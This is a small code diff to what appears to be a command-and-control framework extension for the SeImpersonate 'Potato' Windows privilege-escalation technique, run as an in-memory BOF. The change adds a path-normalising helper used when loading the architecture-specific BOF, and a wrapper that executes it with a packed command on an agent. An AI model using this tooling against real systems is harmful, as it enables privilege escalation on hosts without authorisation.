@@ -7,9 +7,17 @@ var metadata = {
     description: "SeImpersonate 土豆家族（Win7+），BOF 内存执行"
 };
 
+// ---------- 公共：定位 bin/ 目录（script_dir() 一般已带结尾 /，这里再兜一层）----------
+function kitDir() {
+    let d = ax.script_dir();
+    if (d.length && d[d.length - 1] !== "/" && d[d.length - 1] !== "\\")
+        d = d + "/";
+    return d;
+}
+
 // ---------- 公共：跑 potato_tail.<arch>.o ----------
 function runTail(id, cmdline, mode, cmd, taskName, hook) {
-    let bof = ax.script_dir() + "bin/potato_tail." + ax.arch(id) + ".o";
+    let bof = kitDir() + "bin/potato_tail." + ax.arch(id) + ".o";
     let p   = ax.bof_pack("int,wstr", [mode, cmd]);
     if (hook)
         ax.execute_alias(id, cmdline, `execute bof "${bof}" ${p}`, taskName, hook);
